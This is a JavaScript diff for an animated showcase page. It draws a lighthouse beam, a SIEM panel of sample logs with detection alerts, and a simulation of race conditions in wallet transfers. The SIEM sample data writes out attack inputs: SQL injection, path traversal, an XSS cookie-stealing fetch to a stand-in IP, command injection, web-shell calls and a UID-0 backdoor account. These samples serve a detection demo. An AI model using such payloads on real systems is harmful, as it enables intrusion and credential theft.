+      const q = H3.tag(); if (q && p < .3) { const s = H3.project(q); tilt = mix(tilt, clamp((s.x - tagX) * 3 - 3, -22, 22), .14); tagX = s.x; pull.style.transform = `translate(${(s.x - pull.offsetWidth / 2).toFixed(1)}px,${(s.y - 12).toFixed(1)}px) rotate(${tilt.toFixed(1)}deg)`; }
+      pull.style.opacity = f; pull.style.visibility = f < .02 ? 'hidden' : '';
+    }
+  };
+})();
+
+/* ======================================================================
+   The watchtower's light: a beam turning round a vertical axis, seen from the side
+   ====================================================================== */
+const tower = (() => {
+  const sec = $('#awake'), beam = $('#beam'), lamp = $('#lamp'); let a = .4;
+  return { tick(y, dt) {
+    if (calm) return; const r = sec.offsetTop; if (y + innerHeight < r || y > r + sec.offsetHeight) return;
+    a += dt * .62; const c = Math.cos(a), s = Math.sin(a);
+    beam.style.transform = `rotate(-5deg) scaleX(${(c || .001).toFixed(4)})`; beam.style.opacity = (.3 + .5 * Math.pow(Math.abs(c), .6)).toFixed(3);
+    const facing = Math.pow(Math.max(0, s), 10); lamp.style.opacity = (.5 + .5 * facing).toFixed(3); lamp.style.transform = `scale(${(.55 + 1.5 * facing).toFixed(3)})`;
+  } };
+})();
+
+/* ======================================================================
+   SIEM: the project's own sample logs, with the alerts its own code raised on them
+   ====================================================================== */
+const WALL = {"lines":[[0,"09:00:00 sshd[59642]: Accepted password for alice from 10.20.0.11 port 44633 ssh2"],[0,"09:00:00 sshd[40389]: session opened for user alice(uid=1001) by (uid=0)"],[0,"09:00:11 sshd[30468]: Accepted password for carol from 10.20.0.13 port 36425 ssh2"],[0,"09:00:11 sshd[1752]: session opened for user carol(uid=1001) by (uid=0)"],[0,"09:01:52 sshd[30992]: Accepted password for carol from 10.20.0.13 port 50752 ssh2"],[0,"09:01:52 sshd[61084]: session opened for user carol(uid=1001) by (uid=0)"],[0,"09:02:15 sshd[49991]: Failed password for bob from 10.20.0.12 port 42752 ssh2"],[0,"09:02:18 sshd[10591]: Accepted password for bob from 10.20.0.12 port 56955 ssh2"],[0,"09:02:18 sshd[30451]: session opened for user bob(uid=1001) by (uid=0)"],[0,"10:15:04 sshd[11142]: Invalid user oracle from 203.0.113.88 port 53412"],[0,"10:15:05 sshd[21541]: Invalid user test from 203.0.113.88 port 30336"],[0,"10:15:06 sshd[46203]: Invalid user ftpuser from 203.0.113.88 port 62242"],[0,"10:15:07 sshd[36769]: Invalid user pi from 203.0.113.88 port 38838"],[0,"10:15:08 sshd[31997]: Invalid user ubnt from 203.0.113.88 port 44609"],[0,"11:40:00 sshd[63801]: Failed password for root from 198.51.100.23 port 38599 ssh2"],[0,"11:40:00 sshd[20050]: Failed password for root from 198.51.100.23 port 63077 ssh2"],[0,"11:40:01 sshd[28379]: Failed password for root from 198.51.100.23 port 35533 ssh2"],[0,"11:40:02 sshd[62279]: Failed password for root from 198.51.100.23 port 40493 ssh2"],[0,"11:40:03 sshd[52343]: Failed password for root from 198.51.100.23 port 38870 ssh2"],[0,"11:40:04 sshd[34272]: Failed password for root from 198.51.100.23 port 50054 ssh2"],[0,"11:40:04 sshd[26585]: Failed password for root from 198.51.100.23 port 57003 ssh2"],[0,"11:40:05 sshd[35080]: Failed password for root from 198.51.100.23 port 39734 ssh2"],[0,"11:40:06 sshd[25641]: Failed password for root from 198.51.100.23 port 42890 ssh2"],[0,"11:40:07 sshd[63837]: Failed password for alice from 198.51.100.24 port 30926 ssh2"],[0,"11:40:08 sshd[26516]: Failed password for bob from 198.51.100.24 port 36955 ssh2"],[0,"11:40:10 sshd[4366]: Failed password for carol from 198.51.100.24 port 34812 ssh2"],[0,"11:40:11 sshd[43354]: Failed password for dave from 198.51.100.24 port 52742 ssh2"],[0,"11:40:13 sshd[62246]: Failed password for erin from 198.51.100.24 port 53160 ssh2"],[0,"11:40:14 sshd[2676]: Failed password for frank from 198.51.100.24 port 31690 ssh2"],[0,"03:07:02 sshd[36871]: Failed password for deploy from 192.0.2.77 port 34555 ssh2"],[0,"03:07:03 sshd[3238]: Failed password for deploy from 192.0.2.77 port 56159 ssh2"],[0,"03:07:04 sshd[43416]: Failed password for deploy from 192.0.2.77 port 42811 ssh2"],[0,"03:07:05 sshd[3964]: Failed password for deploy from 192.0.2.77 port 41361 ssh2"],[0,"03:07:06 sshd[30610]: Failed password for deploy from 192.0.2.77 port 33158 ssh2"],[0,"03:07:07 sshd[32708]: Failed password for deploy from 192.0.2.77 port 42355 ssh2"],[0,"03:07:08 sshd[9463]: Failed password for deploy from 192.0.2.77 port 31341 ssh2"],[0,"03:07:09 sshd[15334]: Accepted password for deploy from 10.20.0.50 port 64729 ssh2"],[0,"03:07:09 sshd[52472]: session opened for user deploy(uid=1001) by (uid=0)"],[0,"03:07:49 sshd[59629]: Accepted password for deploy from 192.0.2.77 port 63872 ssh2"],[0,"03:07:49 sshd[63690]: session opened for user deploy(uid=1001) by (uid=0)"],[0,"03:07:54 sudo[10025]: deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash"],[0,"03:08:02 sudo[11511]: deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/bin/bash -c 'cd /tmp; wg"],[0,"03:08:06 sudo[44333]: deploy : TTY=pts/1 ; PWD=/root ; USER=root ; COMMAND=/usr/sbin/useradd -o -u 0 -g "],[0,"03:08:06 useradd[56336]: new user: name=sysupdate, UID=0, GID=0, home=/root, shell=/bin/bash, from=/dev/"],[0,"16:00:00 sshd[18289]: Accepted password for deploy from 10.20.0.50 port 57386 ssh2"],[0,"16:00:00 sshd[63814]: session opened for user deploy(uid=1001) by (uid=0)"],[0,"16:00:51 sshd[54330]: Accepted password for alice from 10.20.0.11 port 53228 ssh2"],[0,"16:00:51 sshd[63619]: session opened for user alice(uid=1001) by (uid=0)"],[1,"09:00:07 192.0.2.14 GET /account/orders 200 iPhone"],[1,"09:00:19 192.0.2.12 GET /api/cart/items 200 iPhone"],[1,"09:00:24 192.0.2.12 GET /about 200 Windows NT 10.0"],[1,"09:00:30 192.0.2.12 GET /images/logo.png 200 iPhone"],[1,"09:00:39 192.0.2.14 GET /images/logo.png 200 Windows NT 10.0"],[1,"09:00:44 192.0.2.10 GET /about 200 iPhone"],[1,"09:00:50 192.0.2.14 GET /account/orders 200 iPhone"],[1,"09:00:56 192.0.2.13 GET / 200 Macintosh"],[1,"09:01:04 192.0.2.14 GET /products?category=shoes&sort=price 200 iPhone"],[1,"09:01:09 192.0.2.10 GET /search?q=running+shoes 200 iPhone"],[1,"09:01:17 192.0.2.14 GET /static/js/app.js 200 iPhone"],[1,"09:01:26 192.0.2.14 GET /account/orders 200 iPhone"],[1,"09:01:31 192.0.2.10 GET /index.html 200 Macintosh"],[1,"09:01:40 192.0.2.14 GET /account/orders 200 X11"],[1,"09:01:45 192.0.2.14 GET /account/orders 200 iPhone"],[1,"09:02:00 192.0.2.14 GET /static/js/app.js 200 iPhone"],[1,"09:02:09 192.0.2.13 GET /products 200 X11"],[1,"10:15:09 203.0.113.88 GET /.env 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"10:15:10 203.0.113.88 GET /.git/config 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"10:15:10 203.0.113.88 GET /wp-config.php 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"10:15:11 203.0.113.88 GET /backup.zip 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"10:15:11 203.0.113.88 GET /admin/ 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"10:15:11 203.0.113.88 GET /server-status 404 Mozilla/5.00 (Nikto/2.5.0) (Evasions:None) (Test:000001)"],[1,"14:02:00 198.51.100.44 GET /products?id=1%27%20AND%20SLEEP%285%29--%20- 500 sqlmap/1.8.4#stable (https:/"],[1,"14:02:00 198.51.100.44 GET /products?id=1%20UNION%20ALL%20SELECT%20NULL%2Cusername%2Cpassword%20FROM%20u"],[1,"14:02:01 198.51.100.44 GET /products?id=1%27%20OR%20%271%27=%271 500 sqlmap/1.8.4#stable (https://sqlmap"],[1,"14:02:01 198.51.100.44 GET /products?id=1%20AND%201=CAST%28%28SELECT%20version%28%29%29%20AS%20int%29 50"],[1,"14:02:02 198.51.100.44 GET /download?file=../../../etc/passwd 200 sqlmap/1.8.4#stable (https://sqlmap.or"],[1,"14:02:03 198.51.100.44 GET /%24%7B%40java.lang.Runtime%40getRuntime%28%29.exec%28%22id%22%29%7D/ 302 iPh"],[1,"14:02:04 198.51.100.44 GET /search?q=%3Cscript%3Efetch%28%27//198.51.100.44/c?%27%2Bdocument.cookie%29%3"],[1,"14:02:05 198.51.100.44 GET /tools/ping?host=127.0.0.1%3Bcat%20/etc/passwd 200 X11"],[1,"14:02:06 198.51.100.44 GET /tools/ping?host=127.0.0.1%20&&%20whoami 200 iPhone"],[1,"14:02:07 198.51.100.44 POST /account/avatar/upload 201 Macintosh"],[1,"14:02:08 198.51.100.44 GET /uploads/avatars/wso.php?cmd=id 200 Macintosh"],[1,"14:02:09 198.51.100.44 GET /uploads/avatars/wso.php?cmd=uname%20-a 200 Macintosh"],[1,"15:00:00 192.0.2.12 GET /contact 200 iPhone"],[1,"15:00:20 192.0.2.13 GET /images/logo.png 200 Macintosh"],[1,"15:00:40 192.0.2.11 GET /static/js/app.js 200 iPhone"],[1,"15:01:00 192.0.2.13 GET /images/logo.png 200 iPhone"],[1,"15:01:20 192.0.2.12 GET /account/orders 200 iPhone"],[1,"15:01:40 192.0.2.14 GET /static/js/app.js 200 Windows NT 10.0"],[1,"15:02:00 192.0.2.11 GET / 200 Windows NT 10.0"],[1,"15:02:20 192.0.2.12 GET /contact 200 Macintosh"],[1,"15:02:40 192.0.2.12 GET /cart 200 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=720537 503 Macintosh"],[1,"15:03:00 203.0.113.200 GET /search?q=115022 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=582799 503 Macintosh"],[1,"15:03:00 203.0.113.200 GET /search?q=597516 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=590172 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=702869 503 Macintosh"],[1,"15:03:00 203.0.113.200 GET /search?q=106385 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=101115 503 iPhone"],[1,"15:03:00 203.0.113.200 GET /search?q=179595 503 Windows NT 10.0"],[1,"15:03:00 203.0.113.200 GET /search?q=717800 503 Windows NT 10.0"],[1,"15:03:00 203.0.113.200 GET /search?q=795988 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=757448 503 Macintosh"],[1,"15:03:00 203.0.113.200 GET /search?q=677322 503 Windows NT 10.0"],[1,"15:03:00 203.0.113.200 GET /search?q=531237 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=290232 503 Windows NT 10.0"],[1,"15:03:00 203.0.113.200 GET /search?q=305174 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=169231 503 X11"],[1,"15:03:00 203.0.113.200 GET /search?q=268566 503 Windows NT 10.0"],[1,"15:03:00 203.0.113.200 GET /search?q=14545 503 iPhone"],[1,"15:03:00 203.0.113.200 GET /search?q=908585 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=434665 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=60096 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=246652 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=324974 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=98430 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=330275 503 iPhone"],[1,"15:03:01 203.0.113.200 GET /search?q=636754 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=969665 503 iPhone"],[1,"15:03:01 203.0.113.200 GET /search?q=331417 503 Macintosh"],[1,"15:03:01 203.0.113.200 GET /search?q=622915 503 iPhone"],[1,"15:03:01 203.0.113.200 GET /search?q=446824 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=719810 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=903140 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=407946 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=993069 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=60431 503 iPhone"],[1,"15:03:01 203.0.113.200 GET /search?q=921088 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=295102 503 X11"],[1,"15:03:01 203.0.113.200 GET /search?q=303622 503 Windows NT 10.0"],[1,"15:03:01 203.0.113.200 GET /search?q=311367 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=334373 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=568493 503 X11"],[1,"15:03:02 203.0.113.200 GET /search?q=207040 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=756735 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=170000 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=124029 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=131788 503 X11"],[1,"15:03:02 203.0.113.200 GET /search?q=625951 503 X11"],[1,"15:03:02 203.0.113.200 GET /search?q=30193 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=606211 503 Macintosh"],[1,"15:03:02 203.0.113.200 GET /search?q=373264 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=402765 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=250931 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=694780 503 Macintosh"],[1,"15:03:02 203.0.113.200 GET /search?q=812550 503 Macintosh"],[1,"15:03:02 203.0.113.200 GET /search?q=192380 503 Windows NT 10.0"],[1,"15:03:02 203.0.113.200 GET /search?q=693699 503 iPhone"],[1,"15:03:02 203.0.113.200 GET /search?q=932338 503 X11"],[1,"15:03:02 203.0.113.200 GET /search?q=824816 503 Macintosh"],[1,"15:03:02 203.0.113.200 GET /search?q=239344 503 Windows NT 10.0"],[1,"16:00:05 192.0.2.14 GET /products 200 Macintosh"],[1,"16:00:09 192.0.2.14 GET /static/js/app.js 200 X11"],[1,"16:00:16 192.0.2.10 GET / 200 Macintosh"],[1,"16:00:28 192.0.2.13 GET /blog/choosing-the-right-plan 200 Macintosh"],[1,"16:00:37 192.0.2.11 GET /blog/choosing-the-right-plan 200 X11"],[1,"16:00:44 192.0.2.13 GET /images/logo.png 200 Macintosh"],[1,"16:00:59 192.0.2.10 GET /cart 200 Windows NT 10.0"],[1,"16:01:05 192.0.2.11 GET /products?category=shoes&sort=price 200 Windows NT 10.0"],[1,"16:01:10 192.0.2.14 GET /images/logo.png 200 Windows NT 10.0"],[2,"10:15:00 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=40459 DPT=21 SYN"],[2,"10:15:00 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=43020 DPT=22 SYN"],[2,"10:15:00 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=40007 DPT=23 SYN"],[2,"10:15:00 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=54785 DPT=25 SYN"],[2,"10:15:01 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=59026 DPT=53 SYN"],[2,"10:15:01 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=57910 DPT=80 SYN"],[2,"10:15:01 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=42721 DPT=110 SYN"],[2,"10:15:02 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=59992 DPT=139 SYN"],[2,"10:15:02 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=46514 DPT=443 SYN"],[2,"10:15:02 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=48121 DPT=445 SYN"],[2,"10:15:03 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=43958 DPT=1433 SYN"],[2,"10:15:03 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=60351 DPT=3306 SYN"],[2,"10:15:03 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=41463 DPT=3389 SYN"],[2,"10:15:03 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=64636 DPT=5432 SYN"],[2,"10:15:04 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=57906 DPT=6379 SYN"],[2,"10:15:04 kernel: [UFW BLOCK] SRC=203.0.113.88 DST=10.20.0.5 PROTO=TCP SPT=48799 DPT=8080 SYN"],[2,"03:07:00 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=54208 DPT=22 SYN"],[2,"03:07:00 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=60425 DPT=80 SYN"],[2,"03:07:00 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=51023 DPT=443 SYN"],[2,"03:07:01 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=55034 DPT=2222 SYN"],[2,"03:07:01 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=59602 DPT=8080 SYN"],[2,"03:07:02 kernel: [UFW BLOCK] SRC=192.0.2.77 DST=10.20.0.5 PROTO=TCP SPT=47645 DPT=8443 SYN"],[2,"03:08:12 clamd[13190]: /tmp/.cache/update.bin: Eicar-Test-Signature FOUND (md5=44d88612fea8a8f36de82e127"],[2,"03:08:12 clamd[26557]: /tmp/.cache/kworkerd: Unix.Trojan.Mirai-7100807-0 FOUND src=192.0.2.77"],[2,"16:00:20 systemd[34332]: Started Daily apt download activities."]],"alerts":[[177,1,"Port Scan","03:07:00"],[29,1,"SSH Brute Force","03:07:02"],[36,1,"Off-Hours Login","03:07:09"],[38,1,"Off-Hours Login","03:07:49"],[38,1,"Impossible Travel","03:07:49"],[40,1,"Privilege Escalation","03:07:54"],[41,1,"Privilege Escalation","03:08:02"],[41,1,"Suspicious Activity in Shell Commands","03:08:02"],[42,1,"Privilege Escalation","03:08:06"],[43,3,"Privileged User Has Been Created","03:08:06"],[183,1,"IOC Signature Match","03:08:12"],[184,1,"Relevant ClamAV Message","03:08:12"],[161,4,"Port Scan","10:15:00"],[9,4,"Invalid User Probe","10:15:04"],[65,4,"Suspicious IP Reputation","10:15:09"],[65,4,"Sensitive File Access","10:15:09"],[65,4,"Suspicious User Agent","10:15:09"],[65,4,"Suspicious User-Agents Related To Recon Tools","10:15:09"],[66,4,"Sensitive File Access","10:15:10"],[66,4,"Source Code Enumeration Detection by Keyword","10:15:10"],[14,5,"SSH Brute Force","11:40:00"],[23,6,"SSH Brute Force","11:40:07"],[23,6,"Password Spray","11:40:07"],[71,7,"Suspicious IP Reputation","14:02:00"],[71,7,"SQL Injection","14:02:00"],[71,7,"Suspicious User Agent","14:02:00"],[72,7,"SQL Injection Strings In URI","14:02:00"],[71,7,"Suspicious User-Agents Related To Recon Tools","14:02:00"],[73,7,"SQL Injection","14:02:01"],[75,7,"Sensitive File Access","14:02:02"],[75,7,"Path Traversal Exploitation Attempts","14:02:02"],[76,7,"Java Payload Strings","14:02:03"],[77,7,"Cross-Site Scripting (XSS)","14:02:04"],[77,7,"Cross Site Scripting Strings","14:02:04"],[78,7,"Command Injection","14:02:05"],[78,7,"Sensitive File Access","14:02:05"],[79,7,"Command Injection","14:02:06"],[81,7,"Web Shell Upload","14:02:08"],[82,7,"Web Shell Upload","14:02:09"],[92,8,"Activity Spike","15:03:00"]],"key":{"1":["192.0.2.77","deploy"],"3":["sysupdate"],"4":["203.0.113.88"],"5":["198.51.100.23"],"6":["198.51.100.24"],"7":["198.51.100.44"],"8":["203.0.113.200"]}};
+const siem = (() => {
+  const sec = $('#work'), room = $('#room'), wall = $('#wall'), svg = $('#strings'), labs = $('#labs'), cap = $('#cap'), num = $('#num');
+  const files = ['auth.log', 'access.log', 'syslog'], names = { 1: 'Account takeover, 11 alerts', 3: 'New root account, 1 alert', 4: 'Scouting, 8 alerts', 5: 'Brute force, 1 alert', 6: 'Password spray, 2 alerts', 7: 'Web attack, 16 alerts', 8: 'Traffic flood, 1 alert' };
+  const per = {}; WALL.alerts.forEach(([n]) => per[n] = (per[n] || 0) + 1);
+  const esc = s => s.replace(/&/g, '&amp;').replace(/</g, '&lt;');
+  let html = '', cur = -1; const items = [];
+  WALL.lines.forEach(([f, t], n) => { if (f !== cur) { cur = f; items.push(`<span class="f">${files[f]}</span>`); } items.push(`<span class="l${per[n] ? ' hit' : ''}" data-n="${n}">${per[n] ? `<i>${'<b></b>'.repeat(per[n])}</i>` : ''}<span class="t">${esc(t)}</span></span>`); });
+  const inc = {}; WALL.alerts.forEach(([n, i]) => { (inc[i] = inc[i] || []).includes(n) || inc[i].push(n); });
+  const cords = {}, rings = []; let W = 0, H = 0, run = 1, beat = -1, shown = 186, exitX = 0;
+  for (const i in inc) if (inc[i].length > 1) cords[i] = cord(svg, 3.4);
+  const tags = Object.keys(inc).map(i => { const d = document.createElement('div'); d.className = 'lab'; d.textContent = names[i]; labs.append(d); return [i, d]; });
+  function size() {
+    W = room.clientWidth; H = room.clientHeight; if (!W || !H) return; run = sec.offsetHeight - H; room.style.setProperty('--capH', cap.offsetHeight + 4 + 'px');
+    const cols = W < 600 ? 2 : 3, rows = Math.ceil(items.length / cols); wall.style.gridTemplateColumns = `repeat(${cols},minmax(0,1fr))`;
+    wall.style.setProperty('--lh', (wall.clientHeight / rows).toFixed(3) + 'px');
+    if (wall.dataset.c != cols) { wall.dataset.c = cols; wall.innerHTML = Array.from({ length: cols }, (_, c) => `<div>${items.slice(c * rows, (c + 1) * rows).join('')}</div>`).join(''); }
+    const box = room.getBoundingClientRect(), at = {}; const cw = wall.firstChild.clientWidth, one = $('.t', wall), ch = parseFloat(getComputedStyle(one).fontSize) * .6;
+    $$('.hit', wall).forEach(l => { const n = +l.dataset.n, i = WALL.alerts.find(a => a[0] === n)[1], t = WALL.lines[n][1], r = l.getBoundingClientRect(); let k = -1; for (const s of WALL.key[i]) { k = t.indexOf(s); if (k > -1) { k += s.length / 2; break; } } if (k < 0) k = 24; at[n] = [r.left - box.left + Math.min(k * ch, cw * .8), r.top - box.top + r.height / 2]; });
+    exitX = parseFloat(getComputedStyle(document.documentElement).getPropertyValue('--threadX')) || 40;
+    rings.splice(0).forEach(r => r.remove());
+    for (const i in inc) {
+      const pts = inc[i].map((n, k) => [at[n][0] + (i == 7 ? (k % 2 ? 1 : -1) * Math.min(26, cw * .09) : 0), at[n][1]]);
+      if (cords[i]) {
+        const path = [...pts]; if (i == 1) { path.unshift([innerWidth <= innerHeight ? W - 13 : W * .62, -2]); path.push([exitX, H + 1]); }
+        cords[i].set('M' + path.map(q => q.map(v => v.toFixed(1)).join(' ')).join('L'));
+      }
+      pts.forEach(([x, y]) => rings.push(el('circle', { cx: x, cy: y, r: cords[i] ? 3.6 : 6, fill: cords[i] ? '#ffe08c' : 'none', stroke: '#d42a41', 'stroke-width': cords[i] ? 1.6 : 3 }, svg)));
+    }
+    tags.forEach(([i, d]) => { const [x, y] = at[inc[i][0]], w = d.offsetWidth; d.style.transform = `translate(${clamp(x + 16, 8, W - w - 10).toFixed(0)}px,${clamp(y + (i == 3 ? 12 : -26), 6, H - 30).toFixed(0)}px)`; });
+    beat = -1; this.key = null;
+  }
+  return { size, tick(y) {
+    const top = sec.offsetTop; if (y + innerHeight < top || y > top + sec.offsetHeight) return;
+    const p = clamp((y - top) / run); if (p === this.key) return; this.key = p;
+    const b = p < .2 ? 0 : p < .5 ? 1 : 2; if (b !== beat) { beat = b; room.dataset.beat = b; tags.forEach(([, d], k) => { d.style.transitionDelay = b === 2 ? k * 90 + 'ms' : '0ms'; d.classList.toggle('on', b === 2); }); }
+    num.textContent = Math.round(p < .2 ? 186 : p < .3 ? mix(186, 40, ease((p - .2) / .1)) : p < .5 ? 40 : mix(40, 7, ease((p - .5) / .1)));
+    const q = clamp((p - .5) / .42); for (const i in cords) cords[i].draw((calm ? (p >= .5 ? 1 : 0) : ease(i == 1 ? q : q * 1.5)) * cords[i].len);
+    const vis = p >= .5 ? '' : 'none'; rings.forEach(r => r.style.display = vis);
+  } };
+})();
+
+/* ======================================================================
+   PaisaFlow: 100 transfers between five wallets, with or without row locks
+   ====================================================================== */
+const loom = (() => {
+  const box = $('#loom'), c = $('#lc'), x = c.getContext('2d'), lock = $('#lock'), names = ['Asha', 'Ravi', 'Meera', 'Kabir', 'Priya'], start = [29040, 61350, 48900, 52710, 48000];
+  const inr = (n, d = 0) => (n < 0 ? '-₹' : '₹') + Math.abs(n).toLocaleString('en-IN', { minimumFractionDigits: d, maximumFractionDigits: d }), add = a => a.reduce((s, n) => s + n, 0);
+  $('#walTop').innerHTML = names.map((n, i) => `<li>${n}<b>${inr(start[i])}</b></li>`).join(''); $('#walBot').innerHTML = names.map((n, i) => `<li><b>${inr(start[i])}</b>${n}</li>`).join('');
+  const out = $$('#walBot b'); let safe = true, seed = 41, job = null, W = 0, H = 0, seen = false;
+
+  // Each transfer reads two balances, works for a moment, then writes both back.
+  function simulate(safe, seed) {
+    const r = random(seed), T = Array.from({ length: 100 }, (_, i) => { const a = r() * 5 | 0; let b = r() * 4 | 0; if (b >= a) b++; return { i, a, b, amt: 50 + Math.round(r() * 150) * 10, at: r() * 100, work: .8 + r() * 1.9, cut: .3 + r() * .4, lean: r() - .5 }; }).sort((p, q) => p.at - q.at);
+    const bal = [...start], has = names.map(() => []), snaps = [];
+    if (safe) {                                   // locked: anyone else who needs the wallet waits
+      const free = [0, 0, 0, 0, 0];
+      for (const t of T) { t.end = Math.max(t.at, free[t.a], free[t.b]) + t.work; free[t.a] = free[t.b] = t.end; bal[t.a] -= t.amt; bal[t.b] += t.amt; t.ok = true; snaps.push([...bal]); }
+    } else {                                      // unlocked: whoever writes last wins, and earlier writes vanish
+      const ev = T.flatMap(t => [[t.at, 0, t], [t.at + t.work, 1, t]]).sort((p, q) => p[0] - q[0]);
+      for (const [, w, t] of ev) {
+        if (!w) { t.ra = bal[t.a]; t.rb = bal[t.b]; t.ha = has[t.a]; t.hb = has[t.b]; }
+        else { bal[t.a] = t.ra - t.amt; has[t.a] = [...t.ha, t.i]; bal[t.b] = t.rb + t.amt; has[t.b] = [...t.hb, t.i]; t.end = t.at + t.work; snaps.push([...bal]); }
+      }
+      T.forEach(t => { t.ok = has[t.a].includes(t.i) && has[t.b].includes(t.i); });
+    }
+    T.sort((p, q) => p.end - q.end); return { T, snaps, bal, total: add(bal) };
+  }
+  function strings(j) {                           // give every thread its own peg on both beams
+    const gap = parseFloat(getComputedStyle($('#walTop')).columnGap) || 0, w = (W - gap * 4) / 5;
+    for (const [k, key] of [['a', 'x0'], ['b', 'x1']]) names.forEach((_, n) => { const mine = j.T.filter(t => t[k] === n).sort((p, q) => p[k === 'a' ? 'b' : 'a'] - q[k === 'a' ? 'b' : 'a'] || p.i - q.i); mine.forEach((t, i) => t[key] = n * (w + gap) + 5 + (w - 10) * (mine.length > 1 ? i / (mine.length - 1) : .5)); });
+  }
+  function size() { const r = c.getBoundingClientRect(), d = Math.min(devicePixelRatio || 1, 2); if (!r.width) return; W = r.width; H = r.height; c.width = W * d; c.height = H * d; x.setTransform(d, 0, 0, d, 0, 0); if (job) { strings(job); paint(performance.now()); } }
+  const GAP = 26, GROW = 420;
+  function paint(now) {
+    const j = job, T = j.T; x.clearRect(0, 0, W, H); let done = 0, busy = false; const bad = [];
+    x.lineWidth = W < 600 ? .8 : 1.15; x.strokeStyle = '#000'; x.lineCap = 'round'; x.beginPath();
+    T.forEach((t, k) => {
+      const e = calm ? 1e6 : now - j.t0 - k * GAP; if (e <= 0) { busy = true; return; } const g = ease(e / GROW); if (g < 1) busy = true; else done = k + 1;
+      if (!t.ok && e > GROW) { if (e < GROW + 1500) busy = true; bad.push([t, (e - GROW) / 1000]); return; }
+      x.moveTo(t.x0, 0); x.lineTo(mix(t.x0, t.x1, g), H * g);
+    }); x.stroke();
+    for (const pass of [0, 1]) {                  // broken ones: red with a yellow strand, both halves fall
+      x.beginPath(); x.strokeStyle = pass ? '#e9b949' : '#d42a41'; x.lineWidth = pass ? 1 : (W < 600 ? 1.7 : 2.3); x.setLineDash(pass ? [3, 6] : []);
+      for (const [t, s] of bad) {
+        const cx = mix(t.x0, t.x1, t.cut), cy = H * t.cut, len = Math.hypot(cx - t.x0, cy), a0 = Math.atan2(cx - t.x0, cy), a = a0 * Math.exp(-2.6 * s) * Math.cos(8 * s), L = Math.min(len, H * .92) * .96;
+        const ex = t.x0 + Math.sin(a) * L + t.lean * 10 * clamp(s), ey = Math.cos(a) * L; x.moveTo(t.x0, 0); x.quadraticCurveTo(t.x0 + Math.sin(a * .55) * L * .5 - t.lean * 16 * clamp(s), ey * .52, ex, ey);
